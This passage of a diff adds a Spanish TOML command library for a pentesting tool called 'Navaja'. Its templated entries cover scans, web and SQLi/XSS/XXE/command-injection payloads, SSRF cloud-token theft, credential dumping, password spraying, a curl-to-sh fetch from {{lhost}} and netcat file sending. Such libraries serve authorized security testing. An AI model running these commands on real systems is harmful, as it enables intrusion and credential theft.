@@ -1,0 +1,1132 @@
+# Biblioteca incluida en Navaja. {{ip}}, {{dominio}}... se rellenan con el proyecto activo;
+# {{shell:/bin/bash}} propone un valor. Los tuyos van en el comandos.toml de tu carpeta de datos.
+
+[[comando]]
+nombre = "Nmap: puertos TCP completos"
+categoria = "Reconocimiento"
+comando = '''nmap -p- --min-rate 1000 -Pn -oA tcp_{{ip}} {{ip}}'''
+
+[[comando]]
+nombre = "Nmap: servicios y scripts por defecto"
+categoria = "Reconocimiento"
+comando = '''nmap -sC -sV -p {{puerto}} -Pn -oA serv_{{ip}} {{ip}}'''
+
+[[comando]]
+nombre = "Nmap: UDP más comunes"
+categoria = "Reconocimiento"
+comando = '''sudo nmap -sU --top-ports 100 -oA udp_{{ip}} {{ip}}'''
+
+[[comando]]
+nombre = "Subfinder: subdominios"
+categoria = "Reconocimiento"
+comando = '''subfinder -d {{dominio}} -all -silent -o subs_{{dominio}}.txt'''
+
+[[comando]]
+nombre = "httpx: hosts web activos"
+categoria = "Reconocimiento"
+comando = '''httpx -l subs_{{dominio}}.txt -title -status-code -tech-detect -o web_{{dominio}}.txt'''
+
+[[comando]]
+nombre = "Certificados: subdominios en crt.sh"
+categoria = "Reconocimiento"
+comando = '''curl -s "https://crt.sh/?q=%25.{{dominio}}&output=json" | jq -r '.[].name_value' | sort -u'''
+
+[[comando]]
+nombre = "Nmap: solo hosts activos"
+categoria = "Reconocimiento"
+comando = '''nmap -sn {{red:10.0.0.0/24}} -oA hosts'''
+
+[[comando]]
+nombre = "Nmap: scripts de vulnerabilidades"
+categoria = "Reconocimiento"
+comando = '''nmap -sV --script vuln -p {{puerto}} -Pn -oA vuln_{{ip}} {{ip}}'''
+
+[[comando]]
+nombre = "Nmap: puertos abiertos en una línea"
+categoria = "Reconocimiento"
+comando = '''nmap -p- --min-rate 1000 -Pn {{ip}} -oG - | grep -oE '[0-9]+/open' | cut -d/ -f1 | paste -sd,'''
+
+[[comando]]
+nombre = "Masscan: rango completo"
+categoria = "Reconocimiento"
+comando = '''sudo masscan {{red:10.0.0.0/24}} -p1-65535 --rate 1000 -oL masscan.txt'''
+
+[[comando]]
+nombre = "RustScan: puertos y servicios"
+categoria = "Reconocimiento"
+comando = '''rustscan -a {{ip}} --ulimit 5000 -- -sC -sV -oA rust_{{ip}}'''
+
+[[comando]]
+nombre = "Naabu: puertos de una lista"
+categoria = "Reconocimiento"
+comando = '''naabu -list hosts.txt -top-ports 1000 -o puertos.txt'''
+
+[[comando]]
+nombre = "Amass: subdominios pasivos"
+categoria = "Reconocimiento"
+comando = '''amass enum -passive -d {{dominio}} -o amass_{{dominio}}.txt'''
+
+[[comando]]
+nombre = "Katana: rastrear el sitio"
+categoria = "Reconocimiento"
+comando = '''katana -u {{url}} -d 3 -jc -o urls.txt'''
+
+[[comando]]
+nombre = "gau: URL históricas"
+categoria = "Reconocimiento"
+comando = '''gau --subs {{dominio}} | sort -u > gau_{{dominio}}.txt'''
+
+[[comando]]
+nombre = "WhatWeb: tecnologías"
+categoria = "Reconocimiento"
+comando = '''whatweb -a 3 {{url}}'''
+
+[[comando]]
+nombre = "theHarvester: correos y hosts"
+categoria = "Reconocimiento"
+comando = '''theHarvester -d {{dominio}} -b all -f harvester_{{dominio}}'''
+
+[[comando]]
+nombre = "Whois: datos del dominio"
+categoria = "Reconocimiento"
+comando = '''whois {{dominio}}'''
+
+[[comando]]
+nombre = "gowitness: capturas de una lista"
+categoria = "Reconocimiento"
+comando = '''gowitness scan file -f web_{{dominio}}.txt --screenshot-path capturas'''
+
+[[comando]]
+nombre = "Shodan: buscar por dominio"
+categoria = "Reconocimiento"
+comando = '''shodan domain {{dominio}}'''
+
+[[comando]]
+nombre = "DNS: todos los registros"
+categoria = "DNS"
+comando = '''dig {{dominio}} ANY +noall +answer'''
+
+[[comando]]
+nombre = "DNS: transferencia de zona"
+categoria = "DNS"
+comando = '''dig axfr {{dominio}} @{{ip}}'''
+
+[[comando]]
+nombre = "DNS: SPF y DMARC"
+categoria = "DNS"
+comando = '''dig +short TXT {{dominio}}; dig +short TXT _dmarc.{{dominio}}'''
+
+[[comando]]
+nombre = "dnsx: resolver una lista"
+categoria = "DNS"
+comando = '''dnsx -l subs_{{dominio}}.txt -a -resp -o resueltos.txt'''
+
+[[comando]]
+nombre = "Gobuster: subdominios por diccionario"
+categoria = "DNS"
+comando = '''gobuster dns -d {{dominio}} -w {{wordlist}} -o dns_{{dominio}}.txt'''
+
+[[comando]]
+nombre = "dnsrecon: enumeración estándar"
+categoria = "DNS"
+comando = '''dnsrecon -d {{dominio}} -t std'''
+
+[[comando]]
+nombre = "DNS: resolución inversa"
+categoria = "DNS"
+comando = '''dig -x {{ip}} +short'''
+
+[[comando]]
+nombre = "ffuf: directorios"
+categoria = "Web"
+comando = '''ffuf -u {{url}}/FUZZ -w {{wordlist}} -ac -c -o ffuf_dirs.json'''
+
+[[comando]]
+nombre = "ffuf: virtual hosts"
+categoria = "Web"
+comando = '''ffuf -u {{url}} -H "Host: FUZZ.{{dominio}}" -w {{wordlist}} -ac -c'''
+
+[[comando]]
+nombre = "ffuf: parámetros GET"
+categoria = "Web"
+comando = '''ffuf -u "{{url}}?FUZZ=1" -w {{wordlist}} -ac -c'''
+
+[[comando]]
+nombre = "Gobuster: directorios con extensiones"
+categoria = "Web"
+comando = '''gobuster dir -u {{url}} -w {{wordlist}} -x php,txt,html,bak -o gobuster.txt'''
+
+[[comando]]
+nombre = "Nuclei: severidad media o superior"
+categoria = "Web"
+comando = '''nuclei -u {{url}} -severity medium,high,critical -o nuclei.txt'''
+
+[[comando]]
+nombre = "sqlmap: desde petición guardada"
+categoria = "Web"
+comando = '''sqlmap -r peticion.txt --batch --level 2 --risk 1'''
+
+[[comando]]
+nombre = "curl: cabeceras de respuesta"
+categoria = "Web"
+comando = '''curl -skI {{url}}'''
+
+[[comando]]
+nombre = "curl: a través de Burp"
+categoria = "Web"
+comando = '''curl -sk -x http://127.0.0.1:8080 {{url}}'''
+
+[[comando]]
+nombre = "curl: prueba de CORS"
+categoria = "Web"
+comando = '''curl -skI -H "Origin: https://ejemplo.invalid" {{url}} | grep -i access-control'''
+
+[[comando]]
+nombre = "WPScan: plugins y usuarios"
+categoria = "Web"
+comando = '''wpscan --url {{url}} -e vp,u'''
+
+[[comando]]
+nombre = "ffuf: valores de un POST"
+categoria = "Web"
+comando = '''ffuf -u {{url}} -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "usuario=admin&clave=FUZZ" -w {{wordlist}} -fc 401'''
+
+[[comando]]
+nombre = "ffuf: extensiones de un archivo"
+categoria = "Web"
+comando = '''ffuf -u {{url}}/indexFUZZ -w /usr/share/seclists/Discovery/Web-Content/web-extensions.txt -c'''
+
+[[comando]]
+nombre = "feroxbuster: recursivo"
+categoria = "Web"
+comando = '''feroxbuster -u {{url}} -w {{wordlist}} -x php,html,txt -o ferox.txt'''
+
+[[comando]]
+nombre = "dirsearch: directorios"
+categoria = "Web"
+comando = '''dirsearch -u {{url}} -e php,html,js,txt -o dirsearch.txt'''
+
+[[comando]]
+nombre = "Nikto: revisión del servidor"
+categoria = "Web"
+comando = '''nikto -h {{url}} -o nikto.html'''
+
+[[comando]]
+nombre = "Nuclei: solo CVE"
+categoria = "Web"
+comando = '''nuclei -u {{url}} -tags cve -o nuclei_cve.txt'''
+
+[[comando]]
+nombre = "sqlmap: URL con parámetros"
+categoria = "Web"
+comando = '''sqlmap -u "{{url}}" --batch --dbs'''
+
+[[comando]]
+nombre = "sqlmap: extraer una tabla"
+categoria = "Web"
+comando = '''sqlmap -r peticion.txt --batch -D {{base}} -T {{tabla}} --dump'''
+
+[[comando]]
+nombre = "dalfox: XSS reflejado"
+categoria = "Web"
+comando = '''dalfox url "{{url}}"'''
+
+[[comando]]
+nombre = "Arjun: parámetros ocultos"
+categoria = "Web"
+comando = '''arjun -u {{url}} -oJ arjun.json'''
+
+[[comando]]
+nombre = "curl: métodos permitidos"
+categoria = "Web"
+comando = '''curl -sk -X OPTIONS -i {{url}} | grep -i '^allow''''
+
+[[comando]]
+nombre = "curl: medir cada fase"
+categoria = "Web"
+comando = '''curl -sko /dev/null -w 'dns %{time_namelookup}  tls %{time_appconnect}  total %{time_total}  código %{http_code}\n' {{url}}'''
+
+[[comando]]
+nombre = "curl: forzar la IP de un host"
+categoria = "Web"
+comando = '''curl -sk --resolve {{dominio}}:443:{{ip}} https://{{dominio}}/'''
+
+[[comando]]
+nombre = "curl: subir un archivo"
+categoria = "Web"
+comando = '''curl -sk -F "file=@{{archivo:prueba.txt}}" {{url}}'''
+
+[[comando]]
+nombre = "curl: petición JSON con token"
+categoria = "Web"
+comando = '''curl -sk {{url}} -H "Authorization: Bearer {{token}}" -H "Content-Type: application/json" -d '{"id":1}''''
+
+[[comando]]
+nombre = "GraphQL: introspección"
+categoria = "Web"
+comando = '''curl -sk {{url}} -H "Content-Type: application/json" -d '{"query":"{__schema{types{name fields{name}}}}"}''''
+
+[[comando]]
+nombre = "git-dumper: repositorio expuesto"
+categoria = "Web"
+comando = '''git-dumper {{url}}/.git/ repositorio'''
+
+[[comando]]
+nombre = "jwt_tool: revisar un token"
+categoria = "Web"
+comando = '''python3 jwt_tool.py {{token}} -M at -t {{url}} -rh "Authorization: Bearer {{token}}"'''
+
+[[comando]]
+nombre = "JoomScan: revisar Joomla"
+categoria = "Web"
+comando = '''joomscan -u {{url}}'''
+
+[[comando]]
+nombre = "droopescan: revisar Drupal"
+categoria = "Web"
+comando = '''droopescan scan drupal -u {{url}}'''
+
+[[comando]]
+nombre = "interactsh: recibir conexiones externas"
+categoria = "Web"
+comando = '''interactsh-client -v'''
+
+[[comando]]
+nombre = "SQLi: comprobación con comilla"
+categoria = "Inyección"
+comando = '''' OR '1'='1' -- -'''
+
+[[comando]]
+nombre = "SQLi: número de columnas"
+categoria = "Inyección"
+comando = '''' ORDER BY {{n:1}}-- -'''
+
+[[comando]]
+nombre = "SQLi: UNION de prueba"
+categoria = "Inyección"
+comando = '''' UNION SELECT NULL,NULL,NULL-- -'''
+
+[[comando]]
+nombre = "SQLi: espera en MySQL"
+categoria = "Inyección"
+comando = '''' AND SLEEP(5)-- -'''
+
+[[comando]]
+nombre = "SQLi: espera en PostgreSQL"
+categoria = "Inyección"
+comando = ''''; SELECT pg_sleep(5)-- -'''
+
+[[comando]]
+nombre = "SQLi: espera en SQL Server"
+categoria = "Inyección"
+comando = ''''; WAITFOR DELAY '0:0:5'-- -'''
+
+[[comando]]
+nombre = "XSS: prueba básica"
+categoria = "Inyección"
+comando = '''<script>alert(document.domain)</script>'''
+
+[[comando]]
+nombre = "XSS: atributo de imagen"
+categoria = "Inyección"
+comando = '''"><img src=x onerror=alert(document.domain)>'''
+
+[[comando]]
+nombre = "XSS: SVG"
+categoria = "Inyección"
+comando = '''<svg onload=alert(document.domain)>'''
+
+[[comando]]
+nombre = "SSTI: detección en varios motores"
+categoria = "Inyección"
+comando = '''${7*7} {{7*7}} <%= 7*7 %> #{7*7} *{7*7}'''
+
+[[comando]]
+nombre = "XXE: leer un archivo"
+categoria = "Inyección"
+comando = '''<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/hostname">]><r>&x;</r>'''
+
+[[comando]]
+nombre = "XXE: comprobación externa"
+categoria = "Inyección"
+comando = '''<?xml version="1.0"?><!DOCTYPE r [<!ENTITY % x SYSTEM "http://{{lhost}}:{{lport}}/x.dtd"> %x;]><r/>'''
+
+[[comando]]
+nombre = "LFI: ruta relativa"
+categoria = "Inyección"
+comando = '''../../../../../../etc/passwd'''
+
+[[comando]]
+nombre = "LFI: código fuente en PHP"
+categoria = "Inyección"
+comando = '''php://filter/convert.base64-encode/resource={{archivo:index.php}}'''
+
+[[comando]]
+nombre = "SSRF: metadatos de AWS"
+categoria = "Inyección"
+comando = '''http://169.254.169.254/latest/meta-data/iam/security-credentials/'''
+
+[[comando]]
+nombre = "SSRF: metadatos de Azure"
+categoria = "Inyección"
+comando = '''curl -s -H "Metadata: true" "http://169.254.169.254/metadata/instance?api-version=2021-02-01"'''
+
+[[comando]]
+nombre = "SSRF: metadatos de Google Cloud"
+categoria = "Inyección"
+comando = '''curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"'''
+
+[[comando]]
+nombre = "Comandos: separadores habituales"
+categoria = "Inyección"
+comando = ''';id |id ||id &&id `id` $(id)'''
+
+[[comando]]
+nombre = "Comandos: comprobación por DNS"
+categoria = "Inyección"
+comando = '''$(nslookup {{lhost}})'''
+
+[[comando]]
+nombre = "CRLF: cabecera inyectada"
+categoria = "Inyección"
+comando = '''%0d%0aX-Prueba:%20navaja'''
+
+[[comando]]
+nombre = "NoSQL: saltar el acceso"
+categoria = "Inyección"
+comando = '''{"usuario":{"$ne":null},"clave":{"$ne":null}}'''
+
+[[comando]]
+nombre = "testssl: revisión completa"
+categoria = "TLS"
+comando = '''testssl.sh --htmlfile tls_{{dominio}}.html {{dominio}}:{{puerto}}'''
+
+[[comando]]
+nombre = "OpenSSL: ver certificado"
+categoria = "TLS"
+comando = '''openssl s_client -connect {{dominio}}:443 -servername {{dominio}} </dev/null | openssl x509 -noout -text'''
+
+[[comando]]
+nombre = "Nmap: cifrados admitidos"
+categoria = "TLS"
+comando = '''nmap --script ssl-enum-ciphers -p {{puerto}} -Pn {{ip}}'''
+
+[[comando]]
+nombre = "sslscan: resumen"
+categoria = "TLS"
+comando = '''sslscan {{dominio}}:{{puerto}}'''
+
+[[comando]]
+nombre = "OpenSSL: fechas del certificado"
+categoria = "TLS"
+comando = '''openssl s_client -connect {{dominio}}:443 -servername {{dominio}} </dev/null 2>/dev/null | openssl x509 -noout -dates -issuer -subject'''
+
+[[comando]]
+nombre = "OpenSSL: crear un certificado de prueba"
+categoria = "TLS"
+comando = '''openssl req -x509 -newkey rsa:2048 -nodes -keyout clave.pem -out cert.pem -days 30 -subj "/CN={{dominio}}"'''
+
+[[comando]]
+nombre = "Hashcat: diccionario"
+categoria = "Contraseñas"
+comando = '''hashcat -m {{modo:1000}} -a 0 hashes.txt {{wordlist}}'''
+
+[[comando]]
+nombre = "Hashcat: diccionario con reglas"
+categoria = "Contraseñas"
+comando = '''hashcat -m {{modo:1000}} -a 0 hashes.txt {{wordlist}} -r /usr/share/hashcat/rules/best64.rule'''
+
+[[comando]]
+nombre = "Hashcat: máscara de 8 caracteres"
+categoria = "Contraseñas"
+comando = '''hashcat -m {{modo:1000}} -a 3 hashes.txt ?u?l?l?l?l?d?d?d'''
+
+[[comando]]
+nombre = "Hashcat: ver lo recuperado"
+categoria = "Contraseñas"
+comando = '''hashcat -m {{modo:1000}} hashes.txt --show'''
+
+[[comando]]
+nombre = "John: diccionario"
+categoria = "Contraseñas"
+comando = '''john --wordlist={{wordlist}} --format={{formato:nt}} hashes.txt'''
+
+[[comando]]
+nombre = "John: ver lo recuperado"
+categoria = "Contraseñas"
+comando = '''john --show --format={{formato:nt}} hashes.txt'''
+
+[[comando]]
+nombre = "John: clave SSH protegida"
+categoria = "Contraseñas"
+comando = '''ssh2john id_rsa > ssh.hash && john --wordlist={{wordlist}} ssh.hash'''
+
+[[comando]]
+nombre = "John: Zip protegido"
+categoria = "Contraseñas"
+comando = '''zip2john {{archivo:datos.zip}} > zip.hash && john --wordlist={{wordlist}} zip.hash'''
+
+[[comando]]
+nombre = "Hydra: SSH"
+categoria = "Contraseñas"
+comando = '''hydra -L usuarios.txt -P {{wordlist}} -t 4 ssh://{{ip}}'''
+
+[[comando]]
+nombre = "Hydra: formulario web"
+categoria = "Contraseñas"
+comando = '''hydra -l {{usuario}} -P {{wordlist}} {{ip}} http-post-form "/login:user=^USER^&pass=^PASS^:F=incorrect"'''
+
+[[comando]]
+nombre = "CeWL: diccionario desde un sitio"
+categoria = "Contraseñas"
+comando = '''cewl {{url}} -d 2 -m 5 -w cewl_{{dominio}}.txt'''
+
+[[comando]]
+nombre = "Crunch: diccionario por patrón"
+categoria = "Contraseñas"
+comando = '''crunch 8 8 -t {{patron:Clave%%%}} -o crunch.txt'''
+
+[[comando]]
+nombre = "hashid: identificar un hash"
+categoria = "Contraseñas"
+comando = '''hashid -m '{{hash}}''''
+
+[[comando]]
+nombre = "NetExec: enumerar SMB"
+categoria = "Red interna"
+comando = '''nxc smb {{ip}} -u '{{usuario}}' -p '{{clave}}' --shares'''
+
+[[comando]]
+nombre = "smbclient: listar recursos sin sesión"
+categoria = "Red interna"
+comando = '''smbclient -N -L //{{ip}}'''
+
+[[comando]]
+nombre = "ldapsearch: base del dominio"
+categoria = "Red interna"
+comando = '''ldapsearch -x -H ldap://{{ip}} -s base namingcontexts'''
+
+[[comando]]
+nombre = "BloodHound: recolección remota"
+categoria = "Red interna"
+comando = '''bloodhound-python -d {{dominio}} -u '{{usuario}}' -p '{{clave}}' -ns {{ip}} -c All --zip'''
+
+[[comando]]
+nombre = "NetExec: probar credenciales en la red"
+categoria = "Red interna"
+comando = '''nxc smb {{red:10.0.0.0/24}} -u '{{usuario}}' -p '{{clave}}' --continue-on-success'''
+
+[[comando]]
+nombre = "NetExec: política de contraseñas"
+categoria = "Red interna"
+comando = '''nxc smb {{ip}} -u '{{usuario}}' -p '{{clave}}' --pass-pol'''
+
+[[comando]]
+nombre = "NetExec: equipos sin firma SMB"
+categoria = "Red interna"
+comando = '''nxc smb {{red:10.0.0.0/24}} --gen-relay-list sin_firma.txt'''
+
+[[comando]]
+nombre = "NetExec: usuarios por RID"
+categoria = "Red interna"
+comando = '''nxc smb {{ip}} -u guest -p '' --rid-brute'''
+
+[[comando]]
+nombre = "NetExec: WinRM"
+categoria = "Red interna"
+comando = '''nxc winrm {{ip}} -u '{{usuario}}' -p '{{clave}}''''
+
+[[comando]]
+nombre = "NetExec: SQL Server"
+categoria = "Red interna"
+comando = '''nxc mssql {{ip}} -u '{{usuario}}' -p '{{clave}}' -q 'SELECT @@version''''
+
+[[comando]]
+nombre = "enum4linux-ng: enumeración completa"
+categoria = "Red interna"
+comando = '''enum4linux-ng -A {{ip}} -oY enum_{{ip}}'''
+
+[[comando]]
+nombre = "smbclient: abrir un recurso"
+categoria = "Red interna"
+comando = '''smbclient //{{ip}}/{{recurso}} -U '{{dominio}}\{{usuario}}%{{clave}}''''
+
+[[comando]]
+nombre = "smbmap: permisos por recurso"
+categoria = "Red interna"
+comando = '''smbmap -H {{ip}} -u '{{usuario}}' -p '{{clave}}' -d {{dominio}}'''
+
+[[comando]]
+nombre = "rpcclient: usuarios sin sesión"
+categoria = "Red interna"
+comando = '''rpcclient -U '' -N {{ip}} -c enumdomusers'''
+
+[[comando]]
+nombre = "SNMP: comunidades habituales"
+categoria = "Red interna"
+comando = '''onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt {{ip}}'''
+
+[[comando]]
+nombre = "SNMP: recorrer todo"
+categoria = "Red interna"
+comando = '''snmpwalk -v2c -c {{comunidad:public}} {{ip}}'''
+
+[[comando]]
+nombre = "NFS: recursos exportados"
+categoria = "Red interna"
+comando = '''showmount -e {{ip}}'''
+
+[[comando]]
+nombre = "Responder: solo escuchar"
+categoria = "Red interna"
+comando = '''sudo responder -I {{interfaz:eth0}} -A'''
+
+[[comando]]
+nombre = "Responder: capturar autenticaciones"
+categoria = "Red interna"
+comando = '''sudo responder -I {{interfaz:eth0}} -wv'''
+
+[[comando]]
+nombre = "xfreerdp: escritorio remoto"
+categoria = "Red interna"
+comando = '''xfreerdp /v:{{ip}} /u:{{usuario}} /p:'{{clave}}' /d:{{dominio}} /cert:ignore /dynamic-resolution +clipboard'''
+
+[[comando]]
+nombre = "evil-winrm: consola remota"
+categoria = "Red interna"
+comando = '''evil-winrm -i {{ip}} -u '{{usuario}}' -p '{{clave}}''''
+
+[[comando]]
+nombre = "MySQL: conectar"
+categoria = "Red interna"
+comando = '''mysql -h {{ip}} -u {{usuario}} -p'{{clave}}''''
+
+[[comando]]
+nombre = "Redis: información del servidor"
+categoria = "Red interna"
+comando = '''redis-cli -h {{ip}} INFO'''
+
+[[comando]]
+nombre = "FTP: descarga anónima"
+categoria = "Red interna"
+comando = '''wget -m --no-passive ftp://anonymous:anonymous@{{ip}}'''
+
+[[comando]]
+nombre = "Kerbrute: usuarios válidos"
+categoria = "Active Directory"
+comando = '''kerbrute userenum -d {{dominio}} --dc {{ip}} usuarios.txt'''
+
+[[comando]]
+nombre = "Kerbrute: una contraseña contra varios usuarios"
+categoria = "Active Directory"
+comando = '''kerbrute passwordspray -d {{dominio}} --dc {{ip}} usuarios.txt '{{clave}}''''
+
+[[comando]]
+nombre = "Impacket: AS-REP roasting"
+categoria = "Active Directory"
+comando = '''impacket-GetNPUsers {{dominio}}/ -dc-ip {{ip}} -usersfile usuarios.txt -no-pass -format hashcat -outputfile asrep.txt'''
+
+[[comando]]
+nombre = "Impacket: Kerberoasting"
+categoria = "Active Directory"
+comando = '''impacket-GetUserSPNs {{dominio}}/{{usuario}}:'{{clave}}' -dc-ip {{ip}} -request -outputfile tgs.txt'''
+
+[[comando]]
+nombre = "Impacket: secretsdump"
+categoria = "Active Directory"
+comando = '''impacket-secretsdump {{dominio}}/{{usuario}}:'{{clave}}'@{{ip}}'''
+
+[[comando]]
+nombre = "Impacket: psexec"
+categoria = "Active Directory"
+comando = '''impacket-psexec {{dominio}}/{{usuario}}:'{{clave}}'@{{ip}}'''
+
+[[comando]]
+nombre = "Impacket: wmiexec con hash"
+categoria = "Active Directory"
+comando = '''impacket-wmiexec -hashes :{{hash}} {{dominio}}/{{usuario}}@{{ip}}'''
+
+[[comando]]
+nombre = "Impacket: pedir un TGT"
+categoria = "Active Directory"
+comando = '''impacket-getTGT {{dominio}}/{{usuario}}:'{{clave}}' -dc-ip {{ip}}'''
+
+[[comando]]
+nombre = "Impacket: ntlmrelayx"
+categoria = "Active Directory"
+comando = '''impacket-ntlmrelayx -tf sin_firma.txt -smb2support'''
+
+[[comando]]
+nombre = "ldapdomaindump: volcado del directorio"
+categoria = "Active Directory"
+comando = '''ldapdomaindump -u '{{dominio}}\{{usuario}}' -p '{{clave}}' {{ip}} -o ldap'''
+
+[[comando]]
+nombre = "ldapsearch: usuarios con SPN"
+categoria = "Active Directory"
+comando = '''ldapsearch -x -H ldap://{{ip}} -D '{{usuario}}@{{dominio}}' -w '{{clave}}' -b '{{base:DC=cliente,DC=com}}' '(&(objectClass=user)(servicePrincipalName=*))' sAMAccountName servicePrincipalName'''
+
+[[comando]]
+nombre = "Certipy: plantillas vulnerables"
+categoria = "Active Directory"
+comando = '''certipy find -u {{usuario}}@{{dominio}} -p '{{clave}}' -dc-ip {{ip}} -vulnerable -stdout'''
+
+[[comando]]
+nombre = "bloodyAD: atributos con permiso de escritura"
+categoria = "Active Directory"
+comando = '''bloodyAD --host {{ip}} -d {{dominio}} -u {{usuario}} -p '{{clave}}' get writable'''
+
+[[comando]]
+nombre = "PowerView: cuentas de administración"
+categoria = "Active Directory"
+comando = '''Get-DomainGroupMember -Identity 'Domain Admins' -Recurse | Select-Object MemberName'''
+
+[[comando]]
+nombre = "nltest: controladores de dominio"
+categoria = "Active Directory"
+comando = '''nltest /dclist:{{dominio}}'''
+
+[[comando]]
+nombre = "Sistema: versión y usuario"
+categoria = "Linux"
+comando = '''id; uname -a; cat /etc/os-release'''
+
+[[comando]]
+nombre = "sudo: permisos del usuario"
+categoria = "Linux"
+comando = '''sudo -l'''
+
+[[comando]]
+nombre = "SUID: binarios con el bit activo"
+categoria = "Linux"
+comando = '''find / -perm -4000 -type f 2>/dev/null'''
+
+[[comando]]
+nombre = "Capabilities: binarios con privilegios"
+categoria = "Linux"
+comando = '''getcap -r / 2>/dev/null'''
+
+[[comando]]
+nombre = "Archivos: con permiso de escritura"
+categoria = "Linux"
+comando = '''find / -writable -type f -not -path '/proc/*' -not -path '/sys/*' 2>/dev/null'''
+
+[[comando]]
+nombre = "Cron: tareas programadas"
+categoria = "Linux"
+comando = '''cat /etc/crontab; ls -la /etc/cron.*; systemctl list-timers --all'''
+
+[[comando]]
+nombre = "Puertos: a la escucha"
+categoria = "Linux"
+comando = '''ss -tulpn'''
+
+[[comando]]
+nombre = "Procesos: de otros usuarios"
+categoria = "Linux"
+comando = '''ps auxf | grep -v "^$(whoami)"'''
+
+[[comando]]
+nombre = "Credenciales: buscar en archivos"
+categoria = "Linux"
+comando = '''grep -rniE '(password|passwd|secret|api_key)\s*[=:]' {{ruta:/var/www}} 2>/dev/null | head -50'''
+
+[[comando]]
+nombre = "LinPEAS: enumeración local"
+categoria = "Linux"
+comando = '''curl -sL http://{{lhost}}:{{lport}}/linpeas.sh | sh'''
+
+[[comando]]
+nombre = "pspy: procesos en tiempo real"
+categoria = "Linux"
+comando = '''./pspy64 -pf -i 1000'''
+
+[[comando]]
+nombre = "Shell: mejorar a TTY"
+categoria = "Linux"
+comando = '''python3 -c 'import pty; pty.spawn("/bin/bash")''''
+
+[[comando]]
+nombre = "Shell: tamaño y colores"
+categoria = "Linux"
+comando = '''export TERM=xterm-256color; stty rows {{filas:50}} columns {{columnas:200}}'''
+
+[[comando]]
+nombre = "Shell: terminal en modo raw"
+categoria = "Linux"
+comando = '''stty raw -echo; fg'''
+
+[[comando]]
+nombre = "Sistema: resumen"
+categoria = "Windows"
+comando = '''systeminfo'''
+
+[[comando]]
+nombre = "Usuario: privilegios y grupos"
+categoria = "Windows"
+comando = '''whoami /all'''
+
+[[comando]]
+nombre = "Usuarios: administradores locales"
+categoria = "Windows"
+comando = '''net localgroup Administrators'''
+
+[[comando]]
+nombre = "Red: conexiones y procesos"
+categoria = "Windows"
+comando = '''netstat -ano'''
+
+[[comando]]
+nombre = "Servicios: rutas sin comillas"
+categoria = "Windows"
+comando = '''wmic service get name,pathname,startmode | findstr /i "auto" | findstr /i /v "C:\Windows\\" | findstr /i /v """'''
+
+[[comando]]
+nombre = "Servicios: permisos de uno"
+categoria = "Windows"
+comando = '''sc.exe qc {{servicio}} & sc.exe sdshow {{servicio}}'''
+
+[[comando]]
+nombre = "Registro: instalar siempre con privilegios"
+categoria = "Windows"
+comando = '''reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated'''
+
+[[comando]]
+nombre = "Credenciales: guardadas en Windows"
+categoria = "Windows"
+comando = '''cmdkey /list'''
+
+[[comando]]
+nombre = "Tareas: programadas con detalle"
+categoria = "Windows"
+comando = '''schtasks /query /fo LIST /v'''
+
+[[comando]]
+nombre = "Parches: instalados"
+categoria = "Windows"
+comando = '''Get-HotFix | Sort-Object InstalledOn -Descending'''
+
+[[comando]]
+nombre = "PowerShell: historial de consola"
+categoria = "Windows"
+comando = '''Get-Content (Get-PSReadLineOption).HistorySavePath'''
+
+[[comando]]
+nombre = "Wi-Fi: claves guardadas"
+categoria = "Windows"
+comando = '''netsh wlan show profile name="{{perfil}}" key=clear'''
+
+[[comando]]
+nombre = "WinPEAS: enumeración local"
+categoria = "Windows"
+comando = '''.\winPEASx64.exe log=winpeas.txt'''
+
+[[comando]]
+nombre = "Python: servidor con subida"
+categoria = "Transferencia"
+comando = '''python3 -m uploadserver {{lport}}'''
+
+[[comando]]
+nombre = "Descargar con curl"
+categoria = "Transferencia"
+comando = '''curl -s http://{{lhost}}:{{lport}}/{{archivo}} -o {{archivo}}'''
+
+[[comando]]
+nombre = "Descargar con wget"
+categoria = "Transferencia"
+comando = '''wget -q http://{{lhost}}:{{lport}}/{{archivo}} -O {{archivo}}'''
+
+[[comando]]
+nombre = "Descargar con PowerShell"
+categoria = "Transferencia"
+comando = '''Invoke-WebRequest -Uri http://{{lhost}}:{{lport}}/{{archivo}} -OutFile {{archivo}}'''
+
+[[comando]]
+nombre = "Impacket: servidor SMB"
+categoria = "Transferencia"
+comando = '''impacket-smbserver -smb2support compartido . -username {{usuario}} -password '{{clave}}''''
+
+[[comando]]
+nombre = "Copiar desde SMB"
+categoria = "Transferencia"
+comando = '''copy \\{{lhost}}\compartido\{{archivo}} .'''
+
+[[comando]]
+nombre = "netcat: recibir un archivo"
+categoria = "Transferencia"
+comando = '''nc -lvnp {{lport}} > {{archivo}}'''
+
+[[comando]]
+nombre = "netcat: enviar un archivo"
+categoria = "Transferencia"
+comando = '''nc -w 3 {{lhost}} {{lport}} < {{archivo}}'''
+
+[[comando]]
+nombre = "SCP: traer un archivo"
+categoria = "Transferencia"
+comando = '''scp {{usuario}}@{{ip}}:{{ruta:/tmp/archivo}} .'''
+
+[[comando]]
+nombre = "rsync: copiar una carpeta"
+categoria = "Transferencia"
+comando = '''rsync -avz {{usuario}}@{{ip}}:{{ruta:/tmp/}} ./copia/'''
+
+[[comando]]
+nombre = "SSH: reenviar un puerto local"
+categoria = "Pivoting"
+comando = '''ssh -N -L {{lport}}:{{destino:127.0.0.1}}:{{puerto}} {{usuario}}@{{ip}}'''
+
+[[comando]]
+nombre = "SSH: reenviar un puerto remoto"
+categoria = "Pivoting"
+comando = '''ssh -N -R {{lport}}:127.0.0.1:{{puerto}} {{usuario}}@{{ip}}'''
+
+[[comando]]
+nombre = "SSH: saltar por otro equipo"
+categoria = "Pivoting"
+comando = '''ssh -J {{usuario}}@{{ip}} {{usuario}}@{{destino}}'''
+
+[[comando]]
+nombre = "Chisel: servidor"
+categoria = "Pivoting"
+comando = '''chisel server -p {{lport}} --reverse'''
+
+[[comando]]
+nombre = "Chisel: cliente SOCKS inverso"
+categoria = "Pivoting"
+comando = '''chisel client {{lhost}}:{{lport}} R:socks'''
+
+[[comando]]
+nombre = "Ligolo-ng: proxy"
+categoria = "Pivoting"
+comando = '''sudo ./proxy -selfcert -laddr 0.0.0.0:{{lport}}'''
+
+[[comando]]
